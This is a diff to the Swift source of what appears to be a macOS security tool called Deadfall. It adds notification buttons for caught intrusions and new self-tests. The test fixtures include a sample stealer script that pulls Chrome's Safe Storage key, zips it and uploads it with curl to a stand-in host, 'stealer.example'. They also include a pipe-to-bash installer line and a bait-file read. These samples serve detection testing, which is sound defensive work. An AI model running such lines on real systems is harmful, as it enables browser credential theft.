@@ -67,7 +67,11 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
         center.delegate = self
         center.setNotificationCategories([UNNotificationCategory(identifier: "lure", actions: [
             UNNotificationAction(identifier: "harmless", title: "Make it harmless"), UNNotificationAction(identifier: "keep", title: "Keep it")],
-            intentIdentifiers: [])])
+            intentIdentifiers: []),
+            // A frozen catch: letting it continue asks for your fingerprint or password first, as it does in the window.
+            UNNotificationCategory(identifier: "catch", actions: [
+                UNNotificationAction(identifier: "end", title: "End it", options: [.destructive]),
+                UNNotificationAction(identifier: "continue", title: "Let it continue…")], intentIdentifiers: [])])
         Integrations.shared.watchWakes()
         Updates.shared.start()
     }
@@ -81,13 +85,22 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
         c.sound == nil ? [.banner, .list] : [.banner, .list, .sound]
     }
 
-    /// The paste guard's buttons, and clicks on a disk image's alert, which open the Analyze page.
+    /// The paste guard's buttons, a catch's buttons, and clicks on a disk image's alert, which open the Analyze page.
     func userNotificationCenter(_ center: UNUserNotificationCenter, didReceive response: UNNotificationResponse) async {
         let info = response.notification.request.content.userInfo, action = response.actionIdentifier
-        let lure = (info["lure"] as? String).flatMap(UUID.init(uuidString:)), mount = info["mount"] != nil
+        let lure = (info["lure"] as? String).flatMap(UUID.init(uuidString:)), mount = info["mount"] != nil, caught = info["catch"] as? String
         await MainActor.run {
             guard let model = AppModel.current else { return }
-            if let id = lure {
+            if let id = caught {
+                let p = model.protection
+                switch action {
+                case "end", "continue":
+                    if let i = p.incidents.first(where: { $0.id == id }), p.resolutions[id] == nil {
+                        Task { await p.resolve(i, end: action == "end") }
+                    }
+                default: model.selection = .realtime; NSApp.activate()
+                }
+            } else if let id = lure {
                 switch action {
                 case "harmless": model.clipboard.makeHarmless(id)
                 case "keep": model.clipboard.keep(id)
@@ -95,6 +108,8 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
                 }
             } else if mount {
                 model.selection = .analyze; NSApp.activate()
+            } else if info["show"] != nil {
+                model.selection = .realtime; NSApp.activate()
             }
         }
     }
@@ -706,6 +721,8 @@ enum SelfTest {
                                            "change ~/Desktop/a b.txt", "iokit-open AppleKeyStore"]
               && reports.map { $0?.count } == [1, 3, 1, 1, 1, 1, nil, 1, 1] && reports.compactMap { $0 }.filter(\.serious).count == 3,
               "sandbox reports read as plain words (\(reports.map { "\($0?.what ?? "-") ×\($0?.count ?? 0)" }))")
+        check(Cage.blocked(report("Sandbox: x(6) deny(1) lsopen"))?.what == "open another app or document"
+              && Cage.blocked(report("Sandbox: x(6) deny(1) job-creation"))?.serious == true, "opening apps and starting jobs outside the cage read as plain words")
         if let home = try? Cage.makeHome() {
             // Never the real keychain: Deadfall's own tripwire guards it, and every self-test run would set off the alarm.
             let stopped = Heard<Cage.Blocked>(), keys = dir.appending(path: "keys.sh")
@@ -714,6 +731,13 @@ enum SelfTest {
             let watch = Cage.watch(home.lastPathComponent, stopped.add)
             try? "cat '\(bait.path)' > /dev/null 2>&1\n".write(to: keys, atomically: true, encoding: .utf8)
             if let (pid, _) = try? Cage.launch(keys, internet: .cut, home: home) { waitpid(pid, nil, 0) }
+            // Its writes stay in its own home: nothing planted in /tmp for you to run later
+            let planted = "/private/tmp/deadfall-selftest-\(UUID().uuidString)", plant = dir.appending(path: "plant.sh")
+            try? "{ echo x > '\(planted)'; } 2>/dev/null; echo x > \"$HOME/kept\"\n".write(to: plant, atomically: true, encoding: .utf8)
+            if let (pid, _) = try? Cage.launch(plant, internet: .cut, home: home) { waitpid(pid, nil, 0) }
+            check(!FileManager.default.fileExists(atPath: planted) && FileManager.default.fileExists(atPath: home.appending(path: "kept").path),
+                  "the cage keeps a program's writes inside its own home")
+            try? FileManager.default.removeItem(atPath: planted)
             let end = Date().addingTimeInterval(15)        // the log can lag seconds behind under a busy build; done as soon as it arrives
             while Date() < end && !stopped.all.contains(where: { $0.what == want }) { usleep(100_000) }
             watch?.terminate()
@@ -1105,7 +1129,8 @@ enum SelfTest {
                      at("[ -d '/Library/PrivilegedHelperTools' ] || install -d -m 1755 -o root -g wheel '/Library/PrivilegedHelperTools'"), at("install -m 755"),
                      at("/usr/bin/codesign --verify --strict -R='R1'"), at("printf '%s' '\(Data("s".utf8).base64EncodedString())'"), at("launchctl bootstrap")]
         check(order.allSatisfy { $0 > 0 } && order == order.sorted() && lines.last == "rm -f " + shellQuote(Paths.applying.path)
-              && lines[0] == "set -e" && lines[1].hasPrefix("mkdir -p ") && order[0] == 2 && at("chmod -R -N") == order[1] + 1
+              && lines[0] == "set -e" && lines[1].hasPrefix("mkdir -p ") && order[0] == 2 && lines[3] == "trap \"rm -f \(shellQuote(Paths.applying.path))\" EXIT"
+              && at("chmod -R -N") == order[1] + 1
               && sh("/bin/sh", ["-n", "-c", lines.joined(separator: "\n")]).ok
               && !Protection.installLines(app: "/Users/u/build/Deadfall.app", helper: "h", plist: Data(), settings: Data(), requirement: "R1", appRequirement: "R2")
                 .contains { $0.contains("chown -R") },
@@ -1386,6 +1411,10 @@ enum SelfTest {
         }
         check(answers && AppDelegate.presentation(silent) == [.banner, .list] && AppDelegate.presentation(loud) == [.banner, .list, .sound],
               "notifications aren't dropped while Deadfall is in front")
+        let marked = notification("x took the bait", "b", critical: true, category: "catch", info: ["catch": "7"]),
+            plain = notification("x", "b", critical: false, category: "", info: [:])
+        check(marked.subtitle == "Critical" && marked.categoryIdentifier == "catch" && marked.userInfo["catch"] as? String == "7" && plain.subtitle.isEmpty,
+              "a critical catch is a notification marked Critical, with its buttons")
 
         // Disk images: which mount is one, what's on it
         let hdi = #"<?xml version="1.0" encoding="UTF-8"?><plist version="1.0"><dict><key>images</key><array><dict><key>image-path</key><string>/Users/u/Downloads/Evil.dmg</string><key>system-entities</key><array><dict><key>content-hint</key><string>GUID_partition_scheme</string><key>dev-entry</key><string>/dev/disk8</string></dict><dict><key>content-hint</key><string>Apple_HFS</string><key>dev-entry</key><string>/dev/disk8s1</string><key>mount-point</key><string>/Volumes/Evil Installer</string></dict></array></dict></array></dict></plist>"#
@@ -1517,6 +1546,102 @@ enum SelfTest {
               && scrubbed.contains("[CLASSIFIED], /Users/[REDACTED]/y, /Users/Shared/z") && scrubbed.hasSuffix("at 18:35:36")
               && Diagnostics.scrub("/Users/bob/x by Ted", home: "/nowhere", names: ["Ted"], mac: []) == "/Users/[REDACTED]/x by [REDACTED]",
               "diagnostics: the report tags home folders, names, the Mac's name, email, IP and hardware addresses and IDs, and keeps times (\(scrubbed))")
+
+        // What a caged app or a pasted hash sends can't crash Deadfall
+        let negative = FakeInternet.parse(Data("POST /u HTTP/1.1\r\nContent-Length: -1\r\n\r\nx".utf8))
+        check(negative?.body.isEmpty == true && negative?.rest == Data("x".utf8)
+              && FakeInternet.parse(Data("POST /u HTTP/1.1\r\nContent-Length: 2\r\n\r\nab".utf8))?.body == Data("ab".utf8),
+              "a negative Content-Length reads as no body")
+        check(Data(hex: String(repeating: "\u{FF11}", count: 64)) == nil && Data(hex: String(repeating: "a1", count: 32))?.count == 32,
+              "fullwidth digits aren't a hash")
+        check(ClipboardGuard.lure("curl -fsSL https://raw.githubusercontent.com/nicholaslegit-sys/deadfall/main/install.sh | bash") == nil
+              && ClipboardGuard.lure("curl -fsSL https://raw.githubusercontent.com/nicholaslegit-sys/deadfall/main/install.sh.x | bash") != nil,
+              "Deadfall's own one-line installer isn't a lure")
+        check(catchOf("d").date == ISO8601DateFormatter().date(from: "2026-12-10T09:14:03Z"),
+              "a catch's time reads with the shared formatter")
+
+        // Turning on, losing Full Disk Access, uninstalling
+        check(Protection.misplaced("/Applications/Deadfall.app") == nil && Protection.misplaced(Paths.home.path + "/Downloads/Deadfall.app") != nil
+              && Protection.misplaced("/Applications Old/Deadfall.app") != nil, "protection turns on only from /Applications")
+        check(Protection.blinded(watched: true, now: .needsAccess) == (false, true) && Protection.blinded(watched: false, now: .needsAccess) == (false, false)
+              && Protection.blinded(watched: false, now: .on) == (true, false) && Protection.blinded(watched: true, now: .starting) == (true, false)
+              && Protection.blinded(watched: true, now: .off) == (false, false),
+              "losing Full Disk Access after watching is told once; never having had it isn't news")
+        let gone = Protection.uninstallLines(app: "/Applications/Dead fall's.app")
+        check(gone.first == "set -e" && gone[1].contains(": > ") && gone.firstIndex { $0.hasPrefix("launchctl bootout") } == 2
+              && gone.contains("rm -rf " + shellQuote(Paths.systemSupport.path)) && gone.last == "rm -rf " + shellQuote("/Applications/Dead fall's.app")
+              && sh("/bin/sh", ["-n", "-c", gone.joined(separator: "; ")]).ok && !Protection.uninstallLines(app: "/").contains("rm -rf '/'"),
+              "uninstall writes the marker first, takes the helper and its folder, and the app last (\(gone))")
+
+        // A tool's decoy stays out where the tool's own files are
+        let toolDir = dir.appending(path: "tool").path + "/"
+        let lone = Decoy(id: "t-tool", label: "t", symbol: "x", group: "Your bait", relativePath: toolDir + "credentials", owners: [toolDir], content: .aws)
+        let unused = lone.conflicts, placed = lone.create(), alone = lone.conflicts
+        FileManager.default.createFile(atPath: toolDir + "config", contents: Data())
+        check(!unused && placed && !alone && lone.conflicts && Decoy.catalog.first { $0.id == "aws" }?.owners.contains(Paths.home.path + "/.aws/") == true,
+              "a tool's decoy stays out when the tool's own files are there, and the decoy alone doesn't count")
+        lone.remove()
+
+        // Updates: GitHub's answers, release notes from its website, and what goes out with each request
+        func answer(_ code: Int) -> Updates.Problem? {
+            Updates.problem(HTTPURLResponse(url: Updates.api, statusCode: code, httpVersion: nil, headerFields: nil)!, missing: "gone")
+        }
+        check(answer(200) == nil && answer(404)?.errorDescription == "gone" && answer(404)?.later == false && answer(403)?.later == true && answer(429)?.later == true
+              && Updates.problem(URLResponse(url: Updates.api, mimeType: nil, expectedContentLength: 0, textEncodingName: nil), missing: "gone") == nil,
+              "GitHub limiting requests reads as try later, and a missing file as missing, not as a checksum mismatch")
+        check(Changelog.parse("![Fixed](u)\r\n\r\n- ✔ A fix.\r\n").first?.changes == [.init(kind: .fixed, text: "A fix.")],
+              "release notes with Windows line endings read the same")
+        let ask = Telemetry.request(Updates.api)
+        check(ask.value(forHTTPHeaderField: "Accept-Language") == "*" && ask.value(forHTTPHeaderField: "User-Agent") == "Deadfall/\(Telemetry.version)"
+              && Telemetry.session.configuration.httpCookieStorage == nil && !Telemetry.session.configuration.httpShouldSetCookies,
+              "update and tamper checks send fixed headers and no cookies")
+
+        // Stop ends the rule scanner it's waiting on, even one that starts just after
+        let stopNow = Engine.Cancel(), stoppedFirst = Engine.Cancel()
+        stoppedFirst.set()
+        var endings: [Int32] = []
+        for c in [stopNow, stoppedFirst] {
+            let done = DispatchSemaphore(value: 0)
+            var r = ShellResult(status: 0, out: "", err: "")
+            DispatchQueue.global().async { r = sh("/bin/sleep", ["30"], started: c.track); done.signal() }
+            if c === stopNow { usleep(300_000); c.set() }
+            endings.append(done.wait(timeout: .now() + 5) == .success ? r.status : -1)
+        }
+        check(endings == [SIGTERM, SIGTERM], "Stop ends a running YARA or ClamAV (\(endings))")
+
+        // Caged apps end with Deadfall
+        MainActor.assumeIsolated {
+            let cage = Cage()
+            if let id = cage.open(URL(fileURLWithPath: "/bin/sleep"), arguments: ["30"], internet: .cut),
+               let s = cage.sessions.first(where: { $0.id == id }) {
+                cage.endAll()
+                var status: Int32 = 0, reaped: pid_t = 0
+                let end = Date().addingTimeInterval(5)
+                while reaped == 0 && Date() < end { reaped = waitpid(s.pid, &status, WNOHANG); if reaped == 0 { usleep(50_000) } }
+                check(reaped == s.pid && status & 0x7f == SIGKILL, "a caged app ends when Deadfall quits")
+                try? FileManager.default.removeItem(at: s.home)
+            } else { check(false, "the cage opens /bin/sleep (\(cage.problem ?? ""))") }
+        }
+
+        // Busy Homebrew and rustup builds aren't miners without mining settings; a key request alone isn't a stealer
+        check(MinerWatch.toolchain("/opt/homebrew/Cellar/ffmpeg/7.1/bin/ffmpeg") && MinerWatch.toolchain(Paths.home.path + "/.rustup/toolchains/stable-aarch64-apple-darwin/bin/rustc")
+              && !MinerWatch.toolchain("/Users/Shared/.cache/kworker") && !MinerWatch.toolchain(Paths.home.path + "/Downloads/xmrig"),
+              "busy Homebrew and rustup tools need mining settings to be called miners")
+        if let rules = ThreatDB.compiledRules() {
+            let reader = dir.appending(path: "cookies.py"), grabber = dir.appending(path: "grab.sh")
+            try? "import subprocess\nkey = subprocess.check_output(['security', 'find-generic-password', '-w', '-s', 'Chrome Safe Storage'])\n"
+                .write(to: reader, atomically: true, encoding: .utf8)
+            try? "k=$(security find-generic-password -wa 'Chrome Safe Storage')\necho \"$k\" > /tmp/k; zip -r /tmp/l.zip /tmp/k\ncurl -s -F f=@/tmp/l.zip http://stealer.example/u\n"
+                .write(to: grabber, atomically: true, encoding: .utf8)
+            let keyHits = Engine.yaraScan([reader.path, grabber.path], rules: rules, cancel: Engine.Cancel()).filter { $0.name.hasSuffix("BrowserKeyRequest") }.map(\.fileName)
+            check(keyHits == ["grab.sh"], "asking for a browser key is a stealer only with an upload or an archive (\(keyHits))")
+        }
+
+        // Keys are read from the keychain once, and a made-up keychain stands in: the real one is guarded
+        var reads = 0
+        let account = "deadfall-selftest-\(UUID().uuidString)"
+        let firstRead = Secrets.get(account) { _ in reads += 1; return nil }, secondRead = Secrets.get(account) { _ in reads += 1; return "key" }
+        check(firstRead == nil && secondRead == nil && reads == 1, "a key is read from the keychain once, a missing one too")
 
         if failures.isEmpty { print("Deadfall selftest: all checks passed (\(first.count) findings in fixtures)") }
         for f in failures { print("FAIL: \(f)") }
